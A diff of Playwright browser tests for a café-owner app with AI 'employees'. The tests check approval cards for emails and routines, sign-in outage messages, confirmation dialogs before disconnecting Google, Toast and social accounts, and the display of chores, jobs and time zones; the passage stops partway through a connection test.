@@ -27,6 +27,8 @@ async function noHorizontalScroll(page) {
 // An owner card stays in the conversation, readable without opening anything, after it is answered or
 // closed, and it is never a step inside the working-steps group.
 async function ownerCard(page, status) {
+  // A card just answered says so before it folds into its record. Until then an earlier record can read the same.
+  await expect(page.locator(".decision-fold[data-state]")).toHaveCount(0, { timeout: 15_000 });
   const card = page.locator(".owner-request, .decision", { hasText: status }).last();
   await expect(card).toBeVisible({ timeout: 15_000 });
   await expect(card.locator('xpath=ancestor::*[@data-slot="tool-fallback-root"]')).toHaveCount(0);
@@ -154,6 +156,17 @@ test("rejects a wrong password, then opens the workspace from real data", async 
   await page.getByRole("button", { name: "Sign in" }).click();
   await expect(page.locator(".form-error")).toContainText("didn't match");
   await page.fill("#password", ownerPassword);
+  // The right password while the sign-in service is down, out of reach or limiting tries: the page never blames it.
+  const failure = page.locator(".form-error"), token = "**/auth/v1/token*", open = { "Access-Control-Allow-Origin": "*" };
+  for (const [answer, words] of [[route => route.fulfill({ status: 503, headers: open, contentType: "application/json", body: JSON.stringify({ code: 503, msg: "Fixture outage" }) }), "can't be reached"],
+    [route => route.fulfill({ status: 429, headers: open, contentType: "application/json", body: JSON.stringify({ code: 429, error_code: "over_request_rate_limit", msg: "Fixture limit" }) }), "Too many tries"], [route => route.abort(), "can't be reached"]]) {
+    await page.route(token, answer);
+    await page.getByRole("button", { name: "Sign in" }).click();
+    await expect(failure).toContainText(words);
+    await expect(failure).not.toContainText("didn't match");
+    await capture(page, "sign-in-unreachable", testInfo);
+    await page.unroute(token);
+  }
   await page.getByRole("button", { name: "Sign in" }).click();
   await expect(page.locator(".rail .biz b")).toHaveText("Harbor Quay Café");
   await expect(page.locator(".rail .emp-item")).toHaveCount(5);
@@ -499,14 +512,12 @@ test("an employee's email shows as the email and is sent only by the owner's Sen
   await signIn(page);
   // The sender shown while the card is open is bound to the approval.
   // The actual server below has no Google grant and must refuse the send.
-  await page.route("**/api/workspace/google", route => route.fulfill({json:{
-    state:"connected",account:"orders@example.test",sends:true,sendBinding:"displayed-grant",services:["gmail"],
-  }}));
+  await page.route("**/api/workforce/action-preview", route => route.fulfill({json:{places:[{service:"gmail",account:"orders@example.test",binding:"displayed-grant"}]}}));
   if (!desktop(testInfo)) await page.getByRole("button", {name:/Open menu/}).click();
   await page.locator(".conv-item", { hasText: "Ready for Saturday's rush?" }).click();
   await page.getByRole("textbox", { name: /Message Luna/ }).fill("Email supplier@example.test that we can meet at 8 pm tomorrow.");
   await page.locator(".aui-composer-root").getByRole("button", { name: /^Send(?: direction)?$/ }).click();
-  const card = page.getByRole("region", { name: /wants to send an email/ }).last();
+  const card = page.getByRole("region", { name: /wants your yes/ }).last();
   const send = card.getByRole("button", { name: "Send", exact: true });
   await expect(send).toBeVisible({ timeout: 20_000 });
   await expect(card).toContainText("Meeting tomorrow");
@@ -522,13 +533,13 @@ test("an employee's email shows as the email and is sent only by the owner's Sen
   // The fixture café has not connected Google: Send explains, and the card stays open.
   const attempt = page.waitForRequest(r=>r.url().endsWith("/approvals") && r.method()==="POST");
   await send.click();
-  expect((await attempt).postDataJSON()).toMatchObject({decision:"approve",sendBinding:"displayed-grant"});
+  expect((await attempt).postDataJSON()).toMatchObject({decision:"approve",bindings:{gmail:"displayed-grant"}});
   await expect(card.getByRole("alert")).toContainText("Connect Google in Connections", { timeout: 20_000 });
   await expect(send).toBeEnabled();
   const receipt = page.waitForResponse(r => r.url().endsWith("/approvals") && r.request().method() === "POST" && r.ok());
   await card.getByRole("button", { name: "Decline", exact: true }).click();
   expect((await receipt).request().postDataJSON()).toMatchObject({ decision: "deny" });
-  await expect(page.locator("[data-slot=aui_message-text]").last()).toContainText("Discarded. Nothing was sent.", { timeout: 20_000 });
+  await expect(page.locator("[data-slot=aui_message-text]").last()).toContainText("Declined. Nothing was sent.", { timeout: 20_000 });
   const discarded = await ownerCard(page, "Email declined");
   await capture(page, "gmail-email-discarded", testInfo);
   await discarded.locator(".owner-line").click();
@@ -601,10 +612,10 @@ test("a recurring routine request stays open after its turn ends and creates a r
     await page.locator(".aui-composer-root").getByRole("button", { name: /^Send(?: direction)?$/ }).click();
     await expect(page.getByRole("button", { name: "Add it", exact: true })).toBeVisible({ timeout: 20_000 });
     await expect(page.getByRole("button", { name: "Decline", exact: true })).toBeVisible();
-    // One compact card: the routine's name and its schedule in words, never the employee's instructions.
+    // One card: the routine's name, its schedule in words, and what it will do.
     const card = await ownerCard(page, name);
     await expect(card).toContainText(/Mondays at 9:00\sAM P[SD]T/);
-    await expect(card).not.toContainText("Review delivery receipts every Monday.");
+    await expect(card).toContainText("Review delivery receipts every Monday.");
     await capture(page, "routine-open-" + suffix, testInfo);
     await work();
     await expect(page.locator("section[aria-label='Regular work'] .lrow", { hasText: name })).toHaveCount(0);
@@ -658,6 +669,106 @@ test("a recurring routine request stays open after its turn ends and creates a r
   await page.reload();
   await expect(page.locator("section[aria-label='Regular work'] .lrow", { hasText: "Morning trading check" })).toBeVisible();
   await expect(row).toHaveCount(0);
+});
+
+test("what an employee plans to do once shows as a chore, never as a card to approve", async ({ page, request }, testInfo) => {
+  const login = await request.post(process.env.OWNER_APP_SUPABASE + "/auth/v1/token?grant_type=password", { data: { email: ownerEmail, password: ownerPassword } });
+  const { access_token: bearer } = await login.json();
+  const { employees } = await (await request.get(url() + "/api/workforce", { headers: { Authorization: "Bearer " + bearer } })).json();
+  const luna = employees.find(e => e.name === "Luna"), leo = employees.find(e => e.name === "Leo");
+  // An earlier journey pauses Luna, and an employee's follow-ups stay paused after that.
+  const authorized = { Authorization: "Bearer " + bearer }, routines = url() + "/api/workforce/" + luna.id + "/routines";
+  for (const routine of (await (await request.get(routines, { headers: authorized })).json()).routines.filter(r => r.status === "paused"))
+    expect((await request.patch(routines + "/" + routine.id, { headers: authorized, data: { operation: "resume" } })).ok()).toBe(true);
+  // The page's own read, with what two employees noted for themselves added. The database test covers which entries those are.
+  await page.route("**/cafe-knowledge?brief=1", async route => {
+    const response = await route.fetch(), brief = await response.json(), at = new Date(Date.now() - 86_400_000).toISOString();
+    await route.fulfill({ response, json: { ...brief, chores: [{ id: crypto.randomUUID(), employeeId: luna.id, title: "Weekend roster recheck", at },
+      { id: crypto.randomUUID(), employeeId: leo.id, title: "Keep the deposit question open until the bank record arrives and the drawer count is confirmed", at }] } });
+  });
+  await signIn(page);
+  await page.goto(url() + "/#work");
+  const chores = page.locator("section[aria-label='Chores']"), regular = page.locator("section[aria-label='Regular work']");
+  await expect(chores.locator(".lrow b")).toHaveText(["Recheck Saturday evening cover", "Weekend roster recheck", "Keep the deposit question open until the bank record arrives and the drawer count is confirmed"], { timeout: 20_000 });
+  await expect(chores.locator(".lrow").first()).toContainText(/Once, /);
+  await expect(regular).toContainText("Weekly owner briefing");
+  await expect(regular).not.toContainText("Recheck Saturday evening cover");
+  await expect(chores.getByRole("button", { name: /Approve|Decline/ })).toHaveCount(0);
+  await expect(page.locator(".decision", { hasText: /roster recheck|deposit question/ })).toHaveCount(0);
+  await noHorizontalScroll(page);
+  await chores.scrollIntoViewIfNeeded();
+  await capture(page, "work-chores", testInfo);
+  // The same list on the employee's page, beside Routines.
+  await page.goto(url() + "/#employee-" + luna.id);
+  await expect(page.locator(".g-row", { hasText: "Chores" }).locator(".vt")).toHaveText("2", { timeout: 20_000 });
+  await page.locator(".g-row", { hasText: "Routines" }).scrollIntoViewIfNeeded();
+  await capture(page, "employee-chores-row", testInfo);
+  await page.locator(".g-row", { hasText: "Routines" }).click();
+  await expect(page.locator(".lrow b", { hasText: "Weekly owner briefing" })).toBeVisible();
+  await expect(page.locator(".lrow b", { hasText: /Recheck Saturday|roster recheck/ })).toHaveCount(0);
+  await page.goBack();
+  await page.locator(".g-row", { hasText: "Chores" }).click();
+  await expect(page.getByRole("heading", { name: "Chores" })).toBeVisible();
+  await expect(page.locator(".lrow b")).toHaveText(["Recheck Saturday evening cover", "Weekend roster recheck"]);
+  await noHorizontalScroll(page);
+  await capture(page, "employee-chores", testInfo);
+  // A scheduled one opens where it can be paused or removed.
+  await page.locator(".lrow", { hasText: "Recheck Saturday evening cover" }).click();
+  await expect(page.locator("aside.panel")).toContainText("Chore");
+  await expect(page.locator("aside.panel").getByRole("button", { name: "Pause", exact: true })).toBeVisible();
+  // One the AI service turned away is never called done. The reliability test covers how the app knows.
+  await page.route("**/api/workforce/*/routines/*", async route => {
+    const response = await route.fetch(), detail = await response.json();
+    await route.fulfill({ response, json: { ...detail, latestDelivery: { ...detail.latestDelivery, refused: { again: true } } } });
+  });
+  await page.locator("aside.panel").getByRole("button", { name: "Check latest delivery" }).click();
+  await expect(page.locator("aside.panel")).toContainText(/Didn’t run\. It was due .* Luna gets it again after their next finished work\./);
+  await expect(page.locator("aside.panel")).not.toContainText("Delivered");
+  await capture(page, "chore-did-not-run", testInfo);
+});
+
+test("Work says how each job ended and why, and Team keeps could run, finished and worked apart", async ({ page, request }, testInfo) => {
+  const login = await request.post(process.env.OWNER_APP_SUPABASE + "/auth/v1/token?grant_type=password", { data: { email: ownerEmail, password: ownerPassword } });
+  const { access_token: bearer } = await login.json();
+  const { employees } = await (await request.get(url() + "/api/workforce", { headers: { Authorization: "Bearer " + bearer } })).json();
+  const alex = employees.find(e => e.name === "Alex"), card = "AICAFE:feature-of-the-week";
+  // The page's own read, with jobs added. The database tests cover how each of them comes to be.
+  await page.route("**/cafe-knowledge?brief=1", async route => {
+    const response = await route.fetch(), brief = await response.json(), at = new Date(Date.now() - 3 * 3_600_000).toISOString(), day = at.slice(0, 10);
+    const job = (title, state, words, more = {}) => ({ id: crypto.randomUUID(), employeeId: alex.id, title, state, words, at, day, sessions: [], ...more });
+    await route.fulfill({ response, json: { ...brief, jobs: [job("Feature of the week", "open", "Waiting for its result on Thu, Jan 14", { result: "Posted the pistachio latte.", responsibility: card }),
+      job("Reply to the review from Sunday", "open", "Blocked · A new Google sign-in"), job("Daily work", "missed", "Refused by the AI service · The AI service turned it away."),
+      job("Feature of the week", "over", "Done", { result: "Posted the date cake. Units sold of the item: 42 units in 7 days. The 4 times 7 days before: 35 units on average.", responsibility: card })],
+      measures: [{ employeeId: alex.id, ran: [22, 28], finished: [14, 16], worked: [2, 3] }],
+      methods: [{ id: crypto.randomUUID(), employeeId: alex.id, title: "One item, one photo", level: "mixed", met: 2, missed: 1 }, { id: crypto.randomUUID(), employeeId: alex.id, title: "Ask for the photo on Friday", level: "untested", met: 0, missed: 0 }] } });
+  });
+  await signIn(page);
+  await page.goto(url() + "/#work");
+  const open = page.locator("section[aria-label='Waiting or blocked']"), missed = page.locator("section[aria-label=\"Didn't run or finish\"]");
+  await expect(open.locator(".lrow small")).toHaveText(["Waiting for its result on Thu, Jan 14 · Posted the pistachio latte.", "Blocked · A new Google sign-in"], { timeout: 20_000 });
+  await expect(missed.locator(".lrow")).toHaveCount(1);
+  await expect(missed).toContainText("Refused by the AI service");
+  await noHorizontalScroll(page);
+  await open.scrollIntoViewIfNeeded();
+  await capture(page, "work-jobs", testInfo);
+  await page.goto(url() + "/#employee-" + alex.id);
+  const measures = page.locator(".g-row", { hasText: "Could run" });
+  await expect(measures).toContainText("22 of 28", { timeout: 20_000 });
+  await expect(page.locator(".g-row", { hasText: "Work Alex could act on" })).toContainText("14 of 16");
+  await expect(page.locator(".g-row", { hasText: "Results that were better" })).toContainText("2 of 3");
+  await measures.scrollIntoViewIfNeeded();
+  await noHorizontalScroll(page);
+  await capture(page, "employee-measures", testInfo);
+  await page.locator(".g-row", { hasText: "Ways of working" }).click();
+  await expect(page.locator(".g-row", { hasText: "One item, one photo" })).toContainText("Mixed · worked 2 of 3");
+  await expect(page.locator(".g-row", { hasText: "Ask for the photo on Friday" })).toContainText("Untested");
+  await capture(page, "employee-methods", testInfo);
+  await page.goto(url() + "/#employee-" + alex.id + "/" + card);
+  await expect(page.getByText("Every week. Units sold of the item for 7 days after, compared with the 4 times 7 days before.")).toBeVisible({ timeout: 20_000 });
+  await expect(page.getByText(/Posted the date cake\. Units sold of the item: 42 units/)).toBeVisible();
+  await page.getByText("Lately", { exact: true }).scrollIntoViewIfNeeded();
+  await noHorizontalScroll(page);
+  await capture(page, "responsibility-lately", testInfo);
 });
 
 test("a suggestion on Home starts a conversation with its prompt", async ({ page }, testInfo) => {
@@ -1094,6 +1205,8 @@ test("adds an employee, changes their look and forgets a lesson", async ({ page 
   const lessonRead = page.waitForResponse(response => response.request().method() === "GET" && new URL(response.url()).pathname === "/api/workforce", { timeout: 5000 });
   try {
     await page.getByRole("button", { name: "Forget" }).first().click();
+    await capture(page, "forget-are-you-sure", testInfo);
+    await page.getByRole("alertdialog").getByRole("button", { name: "Forget", exact: true }).click();
     await lessonHold.started;
     await capture(page, "learned-note-forgotten-before-catalog", testInfo);
     await expect(page.locator(".g-row.static")).toHaveCount(1, { timeout: 750 });
@@ -1258,10 +1371,115 @@ test("one Google account connection returns through the existing owner workspace
   await expect(google.getByText("Connected",{exact:true})).toBeVisible();
   expect(completions).toBe(1);
   await google.click();
+  // Asked first. The answer that comes first to hand keeps it.
+  const sure=page.getByRole("alertdialog");
   await page.getByRole("button",{name:"Disconnect Google"}).click();
+  await expect(sure).toContainText("Are you sure you want to disconnect Google?");
+  await sure.getByRole("button",{name:"Keep it connected"}).click();
+  await expect(sure).toHaveCount(0);
+  expect(disconnects).toBe(0);
+  await page.getByRole("button",{name:"Disconnect Google"}).click();
+  await sure.getByRole("button",{name:"Disconnect",exact:true}).click();
   await expect(connect.getByText("Connect",{exact:true})).toBeVisible();
+  // The way back is where the owner still is.
+  await expect(page.locator("aside.panel").getByRole("button",{name:"Connect Google"})).toBeVisible();
   expect(disconnects).toBe(1);
   await capture(page,"google-disconnected",testInfo);
+});
+
+test("Toast is shown as Toast with its real state, asks before it is disconnected, and can be connected again", async ({ page }, testInfo) => {
+  // Synthetic provider only. What Toast and the saved rows answer is covered by the account and HTTP tests.
+  await signIn(page);
+  const locations = [{ id: "00000000-0000-4000-8000-0000000000a1", name: "Main Street" }];
+  let summary = { state: "connected", locations }, refuse = true; const sent = [];
+  await page.route("**/api/workspace/toast", async route => {
+    const request = route.request();
+    if (request.method() === "DELETE") { sent.push("disconnect"); summary = { state: "disconnected", locations, saved: true }; }
+    if (request.method() === "POST") {
+      sent.push(request.postDataJSON());
+      if (refuse) { refuse = false; return route.fulfill({ status: 409, json: { error: "Toast didn't accept this client ID and client secret. Check both and try again." } }); }
+      summary = { state: "connected", locations };
+    }
+    return route.fulfill({ json: summary });
+  });
+  await page.goto(url() + "/#connections");
+  const connected = page.getByRole("region", { name: "Connected", exact: true }), available = page.getByRole("region", { name: "Available connections" });
+  const panel = page.locator("aside.panel"), sure = page.getByRole("alertdialog");
+  await expect(connected.getByRole("button", { name: "Toast", exact: true })).toContainText("Connected", { timeout: 20_000 });
+  await expect(page.getByText(/records$/)).toHaveCount(0);
+  await noHorizontalScroll(page);
+  await capture(page, "toast-connected", testInfo);
+  await connected.getByRole("button", { name: "Toast", exact: true }).click();
+  await panel.getByRole("button", { name: "Disconnect Toast" }).click();
+  await expect(sure).toContainText("Are you sure you want to disconnect Toast?");
+  await capture(page, "toast-are-you-sure", testInfo);
+  await sure.getByRole("button", { name: "Keep it connected" }).click();
+  expect(sent).toEqual([]);
+  await panel.getByRole("button", { name: "Disconnect Toast" }).click();
+  await sure.getByRole("button", { name: "Disconnect", exact: true }).click();
+  await expect(panel.getByRole("button", { name: "Connect again" })).toBeVisible();
+  // New keys: what Toast refuses is said, and what was typed stays.
+  await panel.getByLabel("Client ID").fill("client-1");
+  await panel.getByLabel("Client secret").fill("fixture-value");
+  await panel.getByLabel("Location GUID").fill("00000000-0000-4000-8000-000000000002");
+  await expect(panel.getByLabel("Client secret")).toHaveAttribute("type", "password");
+  await noHorizontalScroll(page);
+  await capture(page, "toast-connect", testInfo);
+  await panel.getByRole("button", { name: "Connect Toast" }).click();
+  await expect(panel.getByRole("alert")).toContainText("Toast didn't accept");
+  await expect(panel.getByLabel("Client ID")).toHaveValue("client-1");
+  await panel.getByRole("button", { name: "Connect again" }).click();
+  await expect(panel.locator(".kv")).toContainText("Connected");
+  expect(sent).toEqual(["disconnect", { action: "connect", clientId: "client-1", clientSecret: "fixture-value", locations: [{ id: locations[0].id, restaurantId: "00000000-0000-4000-8000-000000000002" }] }, { action: "reconnect" }]);
+  // Not reached is not disconnected: it stays where it was, and nobody is asked to connect it.
+  summary = { state: "unreachable", locations };
+  await page.reload();
+  await expect(connected.getByRole("button", { name: /^Toast/ })).toContainText("Can’t be reached", { timeout: 20_000 });
+  await expect(available.getByRole("button", { name: /Toast/ })).toHaveCount(0);
+  await capture(page, "toast-not-reached", testInfo);
+  // Keys that Toast refuses can be replaced, and the owner can also just end the connection.
+  summary = { state: "needs-reconnect", locations };
+  await page.reload();
+  await available.getByRole("button", { name: "Toast, Reconnect" }).click({ timeout: 20_000 });
+  await expect(panel.getByLabel("Client ID")).toBeVisible();
+  await panel.getByRole("button", { name: "Disconnect Toast" }).click();
+  await sure.getByRole("button", { name: "Disconnect", exact: true }).click();
+  await expect(panel.getByRole("button", { name: "Connect again" })).toBeVisible();
+  await expect(panel.getByRole("button", { name: "Disconnect Toast" })).toHaveCount(0);
+  await capture(page, "toast-reconnect", testInfo);
+  // A café on another till is offered Toast and never told that it is connected.
+  summary = { state: "disconnected", locations, saved: false };
+  await page.reload();
+  await expect(available.getByRole("button", { name: "Connect Toast", exact: true })).toBeVisible({ timeout: 20_000 });
+  await expect(page.getByRole("region", { name: "Connected", exact: true }).getByRole("button", { name: /Toast/ })).toHaveCount(0);
+});
+
+test("removing someone from the staff asks first, and says so when it didn't work", async ({ page }, testInfo) => {
+  await signIn(page);
+  let staff = [{ id: "00000000-0000-4000-8000-0000000000c1", name: "Sam Rivera", email: "sam@example.test" }], fail = true, asked = 0;
+  await page.route("**/api/workforce/staff", route => route.fulfill({ json: { staff } }));
+  await page.route("**/api/workforce/staff/*", route => {
+    if (route.request().method() !== "DELETE") return route.fallback();
+    asked++;
+    if (fail) { fail = false; return route.fulfill({ status: 503, json: { error: "Sam wasn't removed. Try again." } }); }
+    staff = [];
+    return route.fulfill({ status: 204 });
+  });
+  await page.goto(url() + "/#team");
+  const section = page.locator(".staff-section"), sure = page.getByRole("alertdialog", { name: "Remove Sam Rivera?" });
+  const remove = section.getByRole("button", { name: "Remove", exact: true });
+  await remove.click();
+  await capture(page, "staff-are-you-sure", testInfo);
+  await sure.getByRole("button", { name: "Cancel" }).click();
+  expect(asked).toBe(0);
+  await remove.click();
+  await sure.getByRole("button", { name: "Remove", exact: true }).click();
+  await expect(section.getByRole("alert")).toContainText("Sam wasn't removed");
+  await expect(section).toContainText("Sam Rivera");
+  await remove.click();
+  await sure.getByRole("button", { name: "Remove", exact: true }).click();
+  await expect(section).not.toContainText("Sam Rivera");
+  await expect(section.getByRole("alert")).toHaveCount(0);
 });
 
 test("mobile: navigates with the drawer and reads a conversation without sideways scrolling", async ({ page }, testInfo) => {
@@ -1685,8 +1903,9 @@ test("the café computer is one Computer panel: live screen with Take control, c
   await expect(pane.getByText("The connection to the café computer was lost.")).toBeVisible();
   expect(actions).not.toContain("take");
   lost=false;
-  if(!desktop(testInfo))await pane.getByRole("button",{name:"Back",exact:true}).click();
-  await take.click();
+  // Beside the open computer the card has no buttons, so there is one place to go on. On a phone the owner can also start over from the card.
+  if(desktop(testInfo)){await expect(take).toHaveCount(0);await pane.getByRole("button",{name:"Reconnect",exact:true}).click();}
+  else{await pane.getByRole("button",{name:"Back",exact:true}).click();await take.click();}
   await expect(pane.getByText(/You're in control/)).toBeVisible();
   expect(actions.filter(type=>type==="take")).toHaveLength(1);
   // In control, giving it back is the answer: the card offers no other that would leave the computer locked.
@@ -1695,22 +1914,29 @@ test("the café computer is one Computer panel: live screen with Take control, c
 });
 
 test("an answer opens with the employee's words, whose face moves once and only for the newest answer in view", async ({ page }, testInfo) => {
-  const spec = says => ({ root: "card", elements: {
-    card: { type: "Card", props: {}, children: ["verdict", "row", "next"] },
+  // The older answer was saved with the library's source card, which employees are no longer offered.
+  const spec = (says, cited) => ({ root: "card", elements: {
+    card: { type: "Card", props: {}, children: ["verdict", "row", "next", ...(cited ? ["source"] : [])] },
+    ...(cited ? { source: { type: "Citation", props: { title: "Orders guide", url: "https://example.com/orders" } } } : {}),
     verdict: { type: "Verdict", props: { status: "unsure", says, figure: "$2,870", figureNote: "so far", catch: { title: "Water bill is missing", detail: "The profit goes down when it comes." } } },
     row: { type: "Row", props: {}, children: ["sales", "costs", "rent"] },
     sales: { type: "Fact", props: { label: "Sales", value: "$38,400", delta: "+6%", trend: "up", upIsGood: true } },
     costs: { type: "Fact", props: { label: "Costs", value: "$35,530", delta: "+8%", trend: "up", upIsGood: false } },
     rent: { type: "Fact", props: { label: "Rent", value: "$2,870", delta: "+2%", trend: "up" } },
     next: { type: "Alert", props: { variant: "info", title: "Next step", description: "Ask for the water bill." } } } });
+  // What the app sends an employee when the owner writes on a plan, as saved conversations hold it.
+  const aboutPlan = "The owner wrote about this plan. Their words are not a yes or a no to it: Offer a pastry with each drink on Monday.\n"
+    + JSON.stringify({ decision: { id: "8b0c7c1e-3a53-4f4e-9c53-0d6f3c1f9a10", revision: 1 }, ownerWords: "try Tuesday" });
   await page.route("**/api/managed-conversations/*/events", async route => {
     const response = await route.fetch({ url: route.request().url().replace(/\/events$/, "") });
     const history = await response.json();
     if (!history.items) return route.fulfill({ response });
     history.status = "idle";
     for (const [turn, says] of [["earlier", "October was close"], ["newest", "You made a profit"]]) {
-      const input = { title: turn, spec: spec(says) };
-      history.items.push({ id: turn + "-ask", turn_id: turn, type: "message", role: "user", status: "completed", content: [{ type: "input_text", text: "Did we make money?" }] },
+      const input = { title: turn, spec: spec(says, turn === "earlier") };
+      const read = (id, server_label, name, source) => ({ id: turn + id, turn_id: turn, type: "mcp_call", status: "completed", server_label, name, failed: false, source });
+      history.items.push({ id: turn + "-ask", turn_id: turn, type: "message", role: "user", status: "completed", content: [{ type: "input_text", text: turn === "newest" ? "Did we make money?" : aboutPlan }] },
+        ...(turn === "newest" ? [read("-till", "aicafe", "toast_locations", "toast"), read("-mail", "google_gmail", "search_threads", "google_gmail")] : []),
         { id: turn + "-card", turn_id: turn, type: "mcp_call", status: "completed", server_label: "aicafe", name: "render_spec", arguments: input,
           output: { ok: true, title: turn, version: 1, elementCount: 7, issues: [], feedback: "" } });
     }
@@ -1729,11 +1955,25 @@ test("an answer opens with the employee's words, whose face moves once and only 
   const older = page.locator(".verdict", { hasText: "October was close" });
   // Out of the owner's sight, the newest answer waits. The older one says nothing at all.
   await older.scrollIntoViewIfNeeded();
+  // The owner reads their own words over the plan they are about, and nothing the app wrote around them.
+  const said = page.locator('[data-slot="aui_user-message-root"]:visible', { hasText: "try Tuesday" });
+  await expect(said.locator(".aui-user-message-content")).toHaveText("try Tuesday");
+  await expect(said.locator(".msg-quote")).toHaveText("Offer a pastry with each drink on Monday.");
+  await expect(said).not.toContainText(/ownerWords|not a yes or a no/);
+  await capture(page, "own-words-on-plan", testInfo);
+  // Its source card is still there, without a box.
+  const cited = page.locator('[data-aui="citation"]:visible');
+  await expect(cited).toContainText("Orders guide");
+  expect(await cited.evaluate(e => getComputedStyle(e).borderTopWidth)).toBe("0px");
   await page.waitForTimeout(600);
   await newest.scrollIntoViewIfNeeded();
   await expect(newest).toContainText("$2,870");
   await expect(newest).toContainText("Water bill is missing");
   await expect(newest.locator(".face")).toHaveAttribute("data-sign", "unsure");
+  // Where it comes from is one small line of plain text, and only under the answer that read something.
+  const line = page.locator(".answer-source");
+  await expect(line).toHaveText(["Sources: Toast, Gmail"]);
+  await expect(line.locator("a, button")).toHaveCount(0);
   // Every number card is there, also one that happens to equal the answer. A change nobody judged has no good or bad colour.
   const change = async label => page.locator('[data-aui="fact"]:visible', { hasText: label }).last().locator('[data-aui="fact-delta"]').evaluate(e => getComputedStyle(e).backgroundColor);
   const [good, bad, unjudged] = [await change("Sales"), await change("Costs"), await change("Rent")];
@@ -1959,11 +2199,11 @@ test("a collapsed tool group still shows when a call failed", async ({page}, tes
 test("an active profile distinguishes a pending catalog from an outage and recovers", async ({ page }, testInfo) => {
   let release;
   const gate = new Promise(resolve => { release = resolve; });
-  let fail = true;
   await page.route("**/api/managed-conversations", async route => {
     if (route.request().method() !== "GET") return route.continue();
     await gate;
-    if (fail) return route.abort("failed");
+    // The app also tries again by itself whenever something changes. Only the owner's Retry gets through.
+    if (!await page.evaluate(() => window.retried)) return route.abort("failed");
     return route.continue();
   });
   const profile = page.locator(".profile-hero");
@@ -1986,7 +2226,9 @@ test("an active profile distinguishes a pending catalog from an outage and recov
     await page.getByRole("button", { name: "Back to Luna" }).click();
   } finally { release(); }
   await expect(status).toHaveText("Activity unavailable");
-  fail = false;
+  await page.evaluate(() => addEventListener("click", event => {
+    if (event.target.closest("button")?.textContent === "Retry") window.retried = true;
+  }, true));
   await profile.getByRole("button", { name: "Retry" }).click();
   await expect(status).toHaveText(/Ready for work|Waiting for you|Working/, { timeout: 15000 });
   await expect(profile.getByText("Retry")).toHaveCount(0);
@@ -2432,6 +2674,34 @@ test("shipped composer glow rotates only while running and honors reduced motion
   await capture(page,"shipped-glow-and-theme",testInfo);
 });
 
+test("on a device in another part of the world, shows its own time beside chats and the café's time for the café", async ({ browser }, testInfo) => {
+  // The café is in California. Tokyo is on the next day for most of it, and its clock never shows the same time.
+  const open = async timezoneId => {
+    const context = await browser.newContext({ ...testInfo.project.use, timezoneId }), page = await context.newPage();
+    await signIn(page);
+    // The greeting is for the person holding the device.
+    const hour = await page.evaluate(() => new Date().getHours());
+    await expect(page.locator(".greet")).toContainText(hour < 5 ? /evening/i : hour < 12 ? /morning/i : hour < 18 ? /afternoon/i : /evening/i);
+    await page.goto(url() + "/#work");
+    await expect(page.locator(".lrow small", { hasText: "Every day at 6:40 AM" }).first()).toBeVisible({ timeout: 20_000 });
+    return { context, page, read: async () => ({ routines: await page.locator("section[aria-label='Regular work'] .lrow small").allTextContents(),
+      chats: await page.locator("section:is([aria-label='Working now'],[aria-label='Finished']) .side").allTextContents() }) };
+  };
+  const devices = await Promise.all([open("America/Los_Angeles"), open("Asia/Tokyo")]);
+  try {
+    await expect.poll(async () => {
+      const [home, away] = await Promise.all(devices.map(device => device.read()));
+      // A routine keeps the café's time and, away from it, says which zone that is. A chat's time is the device's own.
+      const named = home.routines.map(words => words.replace(/(\d+:\d\d [AP]M)/, "$1 ZONE"));
+      const kept = away.routines.map(words => words.replace(/ P[SD]T/, " ZONE"));
+      const times = home.chats.flatMap((words, i) => /\d:\d\d/.test(words) ? [[words, away.chats[i]]] : []);
+      return times.length && times.every(([here, there]) => here !== there) && JSON.stringify(named) === JSON.stringify(kept) ? "right" : JSON.stringify({ home, away });
+    }, { timeout: 20_000 }).toBe("right");
+    await capture(devices[0].page, "work-at-the-cafe", testInfo);
+    await capture(devices[1].page, "work-from-tokyo", testInfo);
+  } finally { await Promise.all(devices.map(device => device.context.close())); }
+});
+
 // The real reconnect route covers focus, draft, stable DOM identity, longer
 // and shorter authoritative completions, missing items and a fresh reader.
 // Do not duplicate this by substituting synthetic SSE at the browser.
@@ -2466,6 +2736,8 @@ test("mobile composer remains stable: streamed text stays visible through the re
   await composer.press("Enter");
   const reply = page.getByText(shown, { exact: true });
   await expect(reply).toBeVisible({ timeout: 15000 });
+  // The café's time went with the message to the employee. The owner never sees it.
+  expect(await page.locator("body").textContent()).not.toContain("cafe_time");
   const first = await reply.elementHandle();
   await composer.fill("Please also check the invoice");
   await expect(composer).toBeFocused();
@@ -2775,10 +3047,10 @@ test("native Interactables document: create, owner edit, employee update, reload
   await capture(page,"interactable-restored",testInfo);
 });
 
-test("Instagram uses the existing shared connection row and native owner callback",async({page},testInfo)=>{
+for(const [service,title] of [["instagram","Instagram"],["facebook","Facebook"]])test(title+" uses the existing shared connection row and native owner callback",async({page},testInfo)=>{
   await signIn(page);
   let linked=false,completed=0;
-  await page.route("**/api/workspace/instagram",async route=>{
+  await page.route("**/api/workspace/social/"+service,async route=>{
     expect(route.request().headers().authorization).toMatch(/^Bearer /);
     if(route.request().method()==="POST"){
       const body=route.request().postDataJSON();
@@ -2788,20 +3060,21 @@ test("Instagram uses the existing shared connection row and native owner callbac
     }else if(route.request().method()==="DELETE")linked=false;
     return route.fulfill({json:{state:linked?"connected":"disconnected"}});
   });
-  await page.route("https://connect.composio.dev/**",route=>route.fulfill({status:303,headers:{location:url()+"/#instagram-consent?session_uri=opaque-fixture"}}));
+  await page.route("https://connect.composio.dev/**",route=>route.fulfill({status:303,headers:{location:url()+"/#social-consent?session_uri=opaque-fixture"}}));
   if(!desktop(testInfo))await page.getByRole("button",{name:/Open menu/}).click();
   await page.getByRole("button",{name:"Connections",exact:true}).click();
   const available=page.getByRole("region",{name:"Available connections"});
-  const row=available.getByRole("button",{name:"Connect Instagram",exact:true});
+  const row=available.getByRole("button",{name:"Connect "+title,exact:true});
   await expect(row).toHaveClass("lrow conn");
   await expect(row.getByText("Connect",{exact:true})).toBeVisible();
   await row.click();
-  const linkedRow=page.getByRole("region",{name:"Connected",exact:true}).getByRole("button",{name:"Instagram",exact:true});
+  const linkedRow=page.getByRole("region",{name:"Connected",exact:true}).getByRole("button",{name:title,exact:true});
   await expect(linkedRow).toBeVisible();
   expect(completed).toBe(1);
   await linkedRow.click();
-  await expect(page.getByRole("button",{name:"Disconnect Instagram"})).toBeVisible();
-  await page.getByRole("button",{name:"Disconnect Instagram"}).click();
+  await expect(page.getByRole("button",{name:"Disconnect "+title})).toBeVisible();
+  await page.getByRole("button",{name:"Disconnect "+title}).click();
